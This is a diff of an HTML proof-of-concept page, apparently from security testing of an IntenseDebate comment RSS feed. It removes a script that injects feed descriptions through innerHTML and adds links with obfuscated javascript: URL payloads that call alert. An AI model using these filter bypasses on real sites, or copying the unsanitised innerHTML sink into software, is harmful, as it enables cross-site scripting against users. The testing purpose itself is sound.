@@ -2,19 +2,7 @@
 <html><head><meta charset="utf-8"><title>Feed Render Proof</title></head>
 <body>
 <h1>Feed Render Proof</h1>
-<div id="feed">loading...</div>
-<script>
-fetch('https://www.intensedebate.com/postRSS/1190895194')
-  .then(function(r){ return r.text(); })
-  .then(function(x){
-    var doc = new DOMParser().parseFromString(x, 'text/xml');
-    var items = doc.querySelectorAll('item');
-    var out = '';
-    items.forEach(function(it){
-      var d = it.querySelector('description');
-      if (d) out += '<div class="item">' + d.textContent + '</div><hr>';
-    });
-    document.getElementById('feed').innerHTML = out;
-  });
-</script>
+<div class="item">IDTEST-Z-003 <a href=" JaVaScRiPt:alert`9`" target="_blank">zlink3</a> </div><hr>
+<div class="item">IDTEST-Z-002 <a href="javas&amp;#x09;cript:alert`8`" target="_blank">zlink2</a> </div><hr>
+<div class="item">IDTEST-Y-002 <a href=" JaVaScRiPt:alert\(3\)" target="_blank">ylink2</a> </div><hr>
 </body></html>
